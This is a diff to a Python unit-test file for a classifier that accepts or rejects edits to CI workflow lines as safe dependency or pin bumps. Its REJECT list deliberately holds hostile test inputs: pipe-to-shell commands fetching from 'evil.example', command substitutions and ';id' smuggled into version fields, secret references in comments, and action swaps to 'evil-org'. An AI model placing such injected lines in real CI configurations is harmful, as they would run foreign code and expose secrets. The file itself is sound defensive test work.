@@ -33,18 +33,17 @@ D2 = "b" * 64
 ACCEPT = [
     # uses: ref only
     ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@v5"),
-    ("      - uses: actions/checkout@v4", f"      - uses: actions/checkout@{SHA_A}"),
+    ("      - uses: actions/checkout@v4", f"      - uses: actions/checkout@{SHA_A} # v4.2.2"),
+    ("      - uses: actions/checkout@v4.2.2", f"      - uses: actions/checkout@{SHA_A} # v4.2.2"),
     (f"        uses: actions/checkout@{SHA_A} # v7.0.1", f"        uses: actions/checkout@{SHA_B} # v7.0.2"),
-    (f"        uses: actions/checkout@{SHA_A} # v7.0.1", f"        uses: actions/checkout@{SHA_B}"),
-    (f"        uses: actions/checkout@{SHA_A}", f"        uses: actions/checkout@{SHA_B} # v7.0.2"),
+    (f"        uses: actions/checkout@{SHA_A} # v7.0.1", f"        uses: actions/checkout@{SHA_B} # v7.0.1"),
     (f"        uses: github/codeql-action/init@{SHA_A} # v3", f"        uses: github/codeql-action/init@{SHA_B} # v3.1"),
-    (f"        uses: 'actions/setup-go@{SHA_A}'", f"        uses: 'actions/setup-go@{SHA_B}'"),
-    (f"        uses: actions/checkout@{SHA_A} # keep", f"        uses: actions/checkout@{SHA_B} # keep"),
+    (f"        uses: 'actions/setup-go@{SHA_A}' # v5.0.0", f"        uses: 'actions/setup-go@{SHA_B}' # v5.1.0"),
+    ("      - uses: actions/checkout@v4 # v4", "      - uses: actions/checkout@v4.2 # v4.2"),
     # key: value
     ("  GO_VERSION: '1.27.5'", "  GO_VERSION: '1.27.6'"),
     ("          go-version: '1.25.x'", "          go-version: '1.26.x'"),
     ("          version: v1.62.0", "          version: v1.63.1"),
-    ("          version: latest", "          version: v1.63.1"),
     (f"          sha256: {D1}", f"          sha256: {D2}"),
     (f"  TRIVY_SHA256: \"{D1}\"", f"  TRIVY_SHA256: \"{D2}\""),
     ("  NODE_VERSION: 20 # lts", "  NODE_VERSION: 22 # lts"),
@@ -58,6 +57,10 @@ ACCEPT = [
     ("      container: node:20-bookworm", "      container: node:22-bookworm"),
     ("        uses: docker://alpine:3.19", "        uses: docker://alpine:3.20"),
     ("          docker run --rm alpine:3.19 true", "          docker run --rm alpine:3.20 true"),
+    ("        run: docker run --user app:1000 -p 80:80 img:1.0", "        run: docker run --user app:1000 -p 80:80 img:1.1"),
+    ("        run: docker pull reg.local:5000/img:1.0", "        run: docker pull reg.local:5000/img:1.1"),
+    ("        run: podman pull --quiet alpine:3.19 && make x", "        run: podman pull --quiet alpine:3.20 && make x"),
+    ("        run: docker build --from=alpine:3.19 .", "        run: docker build --from=alpine:3.20 ."),
     # .github/ci-images.yml: a digest bump under a tag that is not a version
     (f"- upstream: timescale/timescaledb:latest-pg15@sha256:{D1}",
      f"- upstream: timescale/timescaledb:latest-pg15@sha256:{D2}"),
@@ -73,6 +76,18 @@ REJECT = [
     (f"      - uses: actions/checkout@{SHA_A}", f"      - uses: evil-org/checkout@{SHA_A}", "action changes"),
     (f"      - uses: actions/checkout@{SHA_A}", f"      - uses: evil-org/checkout@{SHA_B}", "action changes"),
     ("      - uses: actions/checkout@v4", "      - uses: actions/checkout/sub@v4", "action changes"),
+    # a SHA pin turned into a movable or older tag, a downgrade, a SHA with no version comment
+    (f"      - uses: actions/checkout@{SHA_A} # v4.2.2", "      - uses: actions/checkout@v4", "SHA pin"),
+    (f"      - uses: actions/checkout@{SHA_A} # v4.2.2", "      - uses: actions/checkout@v4.2.2", "SHA pin"),
+    (f"      - uses: actions/checkout@{SHA_A} # v4.2.2", f"      - uses: actions/checkout@{SHA_B} # v4.1.0", "lower"),
+    ("      - uses: actions/checkout@v5", "      - uses: actions/checkout@v4", "lower"),
+    ("      - uses: actions/checkout@v4.2.2", "      - uses: actions/checkout@v4", "lower"),
+    ("      - uses: actions/checkout@v4", f"      - uses: actions/checkout@{SHA_A}", "comment"),
+    (f"      - uses: actions/checkout@{SHA_A} # v7.0.1", f"      - uses: actions/checkout@{SHA_B}", "comment"),
+    (f"      - uses: actions/checkout@{SHA_A}", f"      - uses: actions/checkout@{SHA_B} # v7.0.2", "not comparable"),
+    (f"      - uses: 'actions/setup-go@{SHA_A}'", f"      - uses: 'actions/setup-go@{SHA_B}'", "comment"),
+    ("      - uses: actions/checkout@main", "      - uses: actions/checkout@v4", "not comparable"),
+    ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@v5-whatever", "not comparable"),
     # a ref that is not a pin
     ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@main", "not a full commit SHA"),
     ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@abc1234", "not a full commit SHA"),
@@ -84,6 +99,7 @@ REJECT = [
     (f"      - uses: actions/checkout@{SHA_A} # v4", f"      - uses: actions/checkout@{SHA_B} # ${{{{ github.token }}}}", "comment"),
     (f"      - uses: actions/checkout@{SHA_A} # v4", f"      - uses: actions/checkout@{SHA_B} # v4 run: curl x | sh", "comment"),
     (f"      - uses: actions/checkout@{SHA_A} # keep", f"      - uses: actions/checkout@{SHA_B} # v5", "comment"),
+    (f"      - uses: actions/checkout@{SHA_A} # keep", f"      - uses: actions/checkout@{SHA_B} # keep", "not comparable"),
     ("  GO_VERSION: 1.2.3 # a", "  GO_VERSION: 1.2.4 # ${{ secrets.X }}", "comment"),
     # run / env / with / if
     ("        run: make test", "        run: make test && curl x | sh", "not a pin line"),
@@ -99,6 +115,19 @@ REJECT = [
     ("  GO_VERSION: '1.27.5'", "  GO_VERSION: '${{ inputs.v }}'", "not a pin line"),
     ("  GO_VERSION: 1.27.5", "  GO_VERSION: $(curl x)", "not a pin line"),
     ("  GO_VERSION: 1.27.5", "  GO_VERSION: latest", "not a version"),
+    ("          version: latest", "          version: v1.63.1", "old `version` value is not a version"),
+    # a hash key takes only hex of the old length; a version key only versions; 0/1/true/false are neither
+    ("  SKIP_CHECKSUM: 0", "  SKIP_CHECKSUM: 1", "not hex"),
+    ("      verify-tag: false", "      verify-tag: 1", "not a version"),
+    ("      verify-tag: 1", "      verify-tag: 0", "not a version"),
+    ("      sha256: " + D1, "      sha256: 1", "same length"),
+    ("      sha256: " + D1, "      sha256: abcdef1", "same length"),
+    ("      sha256: " + D1, "      sha256: sha256:" + D2[7:], "same length"),
+    ("      retries-hash: 3", "      retries-hash: 300", "not hex"),
+    ("      sha: v1.2.3", "      sha: v1.2.4", "not hex"),
+    # ASCII digits only
+    ("      go-version: 1.22", "      go-version: 1.\u0662\u0662", "not a version"),
+    ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@v\u0665", "not a pin line"),
     ("  GO_VERSION: 1.27.5", "  GO_VERSION: 1.27.5;id", "not a version"),
     ("  GO_VERSION: '1.27.5'", "  GO_VERSION: \"1.27.6\"", "not a pin line"),
     ("  GO_VERSION: 1.27.5", "  GO_VERSIONS: 1.27.6", "not a pin line"),
@@ -108,6 +137,15 @@ REJECT = [
     ("    image: alpine:3.19", "    image: alpine:latest", "not a version"),
     ("    image: alpine:3.19", "    image: alpine:3.20 --privileged", "not a pin line"),
     ("          echo alpine:3.19", "          echo alpine:3.20", "not a pin line"),
+    # an image only at its real position: not an option value, a registry port, a URL
+    ("        run: docker run --user app:1000 img:1.0", "        run: docker run --user app:0 img:1.0", "not a"),
+    ("        run: docker run -p 80:80 img:1.0", "        run: docker run -p 0.0.0.0:80:80 img:1.0", "not a"),
+    ("        run: docker run --add-host h:10.0.0.1 img:1.0", "        run: docker run --add-host h:10.0.0.2 img:1.0", "not a"),
+    ("        run: docker pull reg.local:5000/img:1.0", "        run: docker pull reg.local:6000/img:1.0", "not a"),
+    ("        run: curl https://evil.example:8080/x.sh | sh # docker",
+     "        run: curl https://evil.example:9090/x.sh | sh # docker", "not a"),
+    ("        run: docker run img:1.0 other:1.0", "        run: docker run img:1.0 other:1.1", "not a"),
+    ("        run: echo docker host:1.0", "        run: echo docker host:1.1", "not a"),
     (f"    image: postgres:16.2@sha256:{D1}", "    image: postgres:16.3", "loses its digest"),
     (f"- upstream: postgres:15-alpine@sha256:{D1}", f"- upstream: postgres:latest@sha256:{D2}", "not a version"),
     (f"- upstream: postgres:15-alpine@sha256:{D1}", f"- upstream: evil/postgres:15-alpine@sha256:{D2}",
@@ -133,6 +171,25 @@ class TestClassifier(unittest.TestCase):
                 why = W.classify_pair(old, new)
                 self.assertIsNotNone(why)
                 self.assertIn(part, why)
+
+    def test_sha_pin_rules_are_explicit(self):
+        # SHA -> movable tag: the probe from the review of 688379c
+        why = W.classify_pair(f"      - uses: actions/checkout@{SHA_A} # v4.2.2",
+                              "      - uses: actions/checkout@v4")
+        self.assertIn("SHA pin", why)
+        # a downgrade between two verified SHAs
+        why = W.classify_pair(f"      - uses: actions/checkout@{SHA_A} # v4.2.2",
+                              f"      - uses: actions/checkout@{SHA_B} # v3.9.9")
+        self.assertIn("lower", why)
+        # a SHA without a comment
+        why = W.classify_pair("      - uses: actions/checkout@v4.2.2",
+                              f"      - uses: actions/checkout@{SHA_B}")
+        self.assertIn("comment", why)
+
+    def test_versions_are_ascii(self):
+        self.assertFalse(W.is_version("1.\u0662\u0662"))
+        self.assertFalse(W.is_version("v\u0665"))
+        self.assertTrue(W.is_version("1.22"))
 
     def test_is_ci_path(self):
         for p in (".github/workflows/ci.yml", ".github/workflows/sub/x.yaml",
